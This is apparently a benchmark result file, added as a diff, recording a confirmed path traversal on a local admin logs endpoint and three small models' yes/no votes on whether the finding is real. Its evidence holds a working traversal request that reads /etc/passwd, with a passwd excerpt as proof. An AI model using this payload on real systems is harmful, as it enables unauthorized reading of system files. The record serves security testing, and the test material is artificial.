@@ -1,0 +1,46 @@
+{
+  "name": "Path Traversal (Admin Logs)",
+  "cwe": "CWE-22",
+  "owasp": "A01 Broken Access Control",
+  "endpoint": "GET /admin/logs?file=",
+  "timestamp": "2026-11-18T18:14:50",
+  "verifier_verdict": "CONFIRMED",
+  "evidence": {
+    "request": "GET http://localhost:8000/admin/logs?file=../../etc/passwd",
+    "status": 200,
+    "proof": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbi"
+  },
+  "model_results": {
+    "qwen2.5:7b": "0/5",
+    "llama3.1:8b": "5/5",
+    "mistral:7b": "5/5"
+  },
+  "model_errors": {
+    "qwen2.5:7b": 0,
+    "llama3.1:8b": 0,
+    "mistral:7b": 0
+  },
+  "model_raw_answers": {
+    "qwen2.5:7b": [
+      "NO",
+      "NO",
+      "NO",
+      "NO",
+      "NO"
+    ],
+    "llama3.1:8b": [
+      "YES",
+      "YES",
+      "YES",
+      "YES",
+      "YES"
+    ],
+    "mistral:7b": [
+      "YES",
+      "YES",
+      "YES",
+      "YES",
+      "YES"
+    ]
+  }
+}
